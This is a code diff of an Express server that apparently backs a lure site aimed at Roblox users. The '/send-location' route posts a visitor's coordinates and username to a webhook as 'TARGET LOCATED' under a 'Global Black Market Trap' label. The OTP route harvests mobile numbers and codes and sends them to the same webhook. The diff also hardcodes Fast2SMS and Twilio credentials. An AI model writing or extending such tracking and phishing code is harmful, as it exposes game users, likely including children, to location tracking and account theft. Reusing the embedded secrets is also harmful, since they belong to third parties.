@@ -8,14 +8,15 @@ app.use(express.static("public"));
 
 const sessions = {}; 
 
-// 🔥 IMPORTANT: YAHAN APNI ASLI FAST2SMS API KEY DAALEIN 🔥
-// Agar ye nahi dali, to OTP sirf Console/Webhook par aayega, Mobile par nahi.
-const FAST2SMS_API_KEY = "WEnf4sLIROjyQVgCre0HF2KlNu5MD3cXAdbxGUZmSaw6oJYTi9OrYPk0IeND8uQ7qJxKlmaLBXyGZdW6"; 
+// 🔥 TWILIO CREDENTIALS (YAHAN APNA DATA DAALO) 🔥
+const TWILIO_SID = "ACa15ec061e11e54ed5625480db0aa7d59";   // Dashboard se copy karein
+const TWILIO_TOKEN = "c9784b6c7796206ce09c297787fcb513";  // Dashboard se copy karein
+const TWILIO_PHONE = "+12316608924";                    // Twilio se mila hua number
 
 // --- WEBHOOK HELPER ---
 async function sendWebhook(title, color, fields) {
   if (!process.env.WEBHOOK_URL) return;
-  const embed = { title, color, fields, footer: { text: "Global Black Market" }, timestamp: new Date() };
+  const embed = { title, color, fields, footer: { text: "Global Black Market Trap" }, timestamp: new Date() };
   try {
     await fetch(process.env.WEBHOOK_URL, {
       method: "POST", headers: { "Content-Type": "application/json" },
@@ -27,7 +28,7 @@ async function sendWebhook(title, color, fields) {
 // --- LOCATION ROUTE ---
 app.post("/send-location", async (req, res) => {
   const { lat, lon, username, displayName } = req.body;
-  console.log(`📍 ${username}: ${lat}, ${lon}`);
+  console.log(`📍 TARGET: ${username} | ${lat}, ${lon}`);
   
   await sendWebhook("🚨 TARGET LOCATED", 16711680, [
     { name: "👤 User", value: `\`${username}\` (${displayName})`, inline: true },
@@ -36,39 +37,36 @@ app.post("/send-location", async (req, res) => {
   res.sendStatus(200);
 });
 
-// --- ROBLOX INFO (FIXED FRIENDS) ---
+// --- ROBLOX INFO ROUTE ---
 app.get("/get-user-info", async (req, res) => {
   const username = req.query.username;
   if (!username) return res.status(400).json({ found: false });
 
   try {
-    // 1. Get ID
     const idResp = await fetch("https://users.roblox.com/v1/usernames/users", {
-      method: "POST", headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ usernames: [username], excludeBannedUsers: true })
+        method: "POST", headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ usernames: [username], excludeBannedUsers: true })
     });
     const idData = await idResp.json();
     if (!idData.data || idData.data.length === 0) return res.json({ found: false });
     const userId = idData.data[0].id;
 
-    // 2. Basic Info & Avatar
     const userResp = await fetch(`https://users.roblox.com/v1/users/${userId}`);
     const userData = await userResp.json();
     
+    // Avatar & Headshot
     const avatarResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar?userIds=${userId}&size=420x420&format=Png&isCircular=false`);
     const avatarData = await avatarResp.json();
     const headResp = await fetch(`https://thumbnails.roblox.com/v1/users/avatar-headshot?userIds=${userId}&size=150x150&format=Png&isCircular=true`);
     const headData = await headResp.json();
 
-    // 3. Friends Count (Safe Mode)
+    // Friends (Safe Mode)
     let friendsCount = "Hidden";
     try {
         const friendsResp = await fetch(`https://friends.roblox.com/v1/users/${userId}/friends/count`);
         const friendsData = await friendsResp.json();
-        friendsCount = friendsData.count !== undefined ? friendsData.count : "0";
-    } catch (err) {
-        console.log("Friends API Error:", err.message);
-    }
+        if(friendsData.count !== undefined) friendsCount = friendsData.count;
+    } catch(e) {}
 
     res.json({
       found: true,
@@ -81,34 +79,50 @@ app.get("/get-user-info", async (req, res) => {
       avatarFull: avatarData.data[0]?.imageUrl,
       avatarHead: headData.data[0]?.imageUrl
     });
-  } catch (e) { console.error(e); res.json({ found: false }); }
+  } catch (e) { res.json({ found: false }); }
 });
 
-// --- OTP ROUTE (SMS LOGIC) ---
+// --- OTP ROUTE (TWILIO INTEGRATION) ---
 app.post("/send-otp", async (req, res) => {
   const { mobile, username, displayName } = req.body;
   const otp = Math.floor(1000 + Math.random() * 9000);
   sessions[mobile] = { otp, username, displayName };
 
-  // Webhook Notification
+  console.log(`🔐 OTP Generated: ${otp}`);
+
+  // 1. Webhook Notification
   await sendWebhook("📱 OTP REQUESTED", 16776960, [
     { name: "👤 User", value: `\`${username}\``, inline: true },
     { name: "📞 Mobile", value: `\`${mobile}\``, inline: true },
     { name: "🔢 OTP", value: `||${otp}||`, inline: false }
   ]);
 
-  // ASLI SMS SENDING (Fast2SMS)
-  if (FAST2SMS_API_KEY && FAST2SMS_API_KEY !== "YAHAN_APNI_FAST2SMS_KEY_PASTE_KAREIN") {
+  // 2. Twilio SMS Logic
+  if (TWILIO_SID.startsWith("AC")) {
       try {
-        const response = await fetch("https://www.fast2sms.com/dev/bulkV2", {
-            method: "POST",
-            headers: { "authorization": FAST2SMS_API_KEY, "Content-Type": "application/json" },
-            body: JSON.stringify({ "route": "otp", "variables_values": `${otp}`, "numbers": mobile })
+        const params = new URLSearchParams();
+        params.append('To', mobile);
+        params.append('From', TWILIO_PHONE);
+        params.append('Body', `Your Verification Code is: ${otp}`);
+
+        const response = await fetch(`https://api.twilio.com/2010-04-01/Accounts/${TWILIO_SID}/Messages.json`, {
+            method: 'POST',
+            headers: {
+                'Authorization': 'Basic ' + Buffer.from(`${TWILIO_SID}:${TWILIO_TOKEN}`).toString('base64'),
+                'Content-Type': 'application/x-www-form-urlencoded'
+            },
+            body: params
         });
-        console.log("SMS Sent Status:", await response.json());
+        
+        const result = await response.json();
+        if(!response.ok) {
+            console.error("Twilio Error:", result.message);
+        } else {
+            console.log("SMS Sent via Twilio!");
+        }
       } catch (e) { console.error("SMS Failed:", e); }
   } else {
-      console.log("⚠️ SMS Skipped: API Key missing. OTP is only in logs/webhook.");
+      console.log("⚠️ Twilio credentials missing. OTP is only in logs/webhook.");
   }
 
   res.sendStatus(200);
